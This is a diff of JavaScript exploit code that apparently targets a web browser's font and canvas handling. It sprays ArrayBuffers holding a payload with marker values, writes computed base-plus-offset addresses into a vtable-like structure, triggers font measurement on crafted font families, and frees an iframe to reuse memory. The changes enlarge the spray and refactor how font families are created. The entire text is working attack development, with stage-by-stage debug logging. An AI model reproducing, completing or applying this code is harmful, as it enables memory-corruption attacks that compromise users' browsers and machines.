@@ -250,30 +250,23 @@ function run(){
     dv.setBigUint64(0x218, bse+0x2b1ae12n, true);
     dv.setBigUint64(0x228, bse+0x5bc81an, true);
     dv.setUint32(4,L,true); dv.setBigUint64(8,B+20n,true);
-    var keep=new Array(96);
+    var keep=new Array(1024);
     var trace=[];
     var pages=[1,2,4,5,6,7,8,9,10,11,12,13];
     _hk("[7] vtable setup nCands="+cands.length);
     plog("X1408S-PRE","B=0x"+B.toString(16)+" acc=0x"+hit.acc.toString(16)+" base=0x"+bse.toString(16)+" T=0x"+T.toString(16)+" nCands="+cands.length);
     var kp=0; var hitMark=false;
     pool=[];
-    swarmMax=4;
-    var vtCtx=idoc.createElement("canvas").getContext("2d");
+    swarmMax=0;
     for(var fi=0; fi<cands.length; fi++){
       _hk("[7+"+fi+"] trying cand "+fi+"/"+cands.length);
-      craftT=cands[fi]; craftCap=2; mode=2;
-      var vfam="V"+fi+"_"+Date.now();
-      var vface=new iw.FontFace(vfam,"local(Helvetica)"); void vface.loaded; idoc.fonts.add(vface);
-      fam=vfam; ctx=vtCtx; pool=[]; armed=true; vtCtx.font="10px "+vfam; vtCtx.measureText("a");
-      pool=[];
-      for(var sj=0; sj<8; sj++){ var sab=new ArrayBuffer(256); new Uint8Array(sab).set(pay); new DataView(sab).setBigUint64(0x20, 0x4B00000000000000n+BigInt(kp), true); keep[kp++]=sab; }
+      craftT=cands[fi]; craftCap=2; mode=2; newFamilyIn(iw,idoc,"S3_"+fi); pool=[];
+      for(var sj=0; sj<64; sj++){ var sab=new ArrayBuffer(256); new Uint8Array(sab).set(pay); new DataView(sab).setBigUint64(0x20, 0x4B00000000000000n+BigInt(kp), true); keep[kp++]=sab; }
       var pg=pages[fi%pages.length];
       var cp=pg*256+0x41;
       try{ var w=ctx1.measureText(String.fromCharCode(cp)).width; trace.push(fi+":"+w); }catch(e){ trace.push(fi+":ERR"); }
       if(dv.getBigUint64(0x378,true)===marker){ hitMark=true; break; }
-      if(fi%3===2) try{idoc.fonts.clear();}catch(e){}
     }
-    vtCtx=null;
     _hk("[7a] pool cleared, freeing iframe");
     try{ ifr.contentDocument.fonts.clear(); document.body.removeChild(ifr); }catch(e){}
     _hk("[7b] iframe freed");
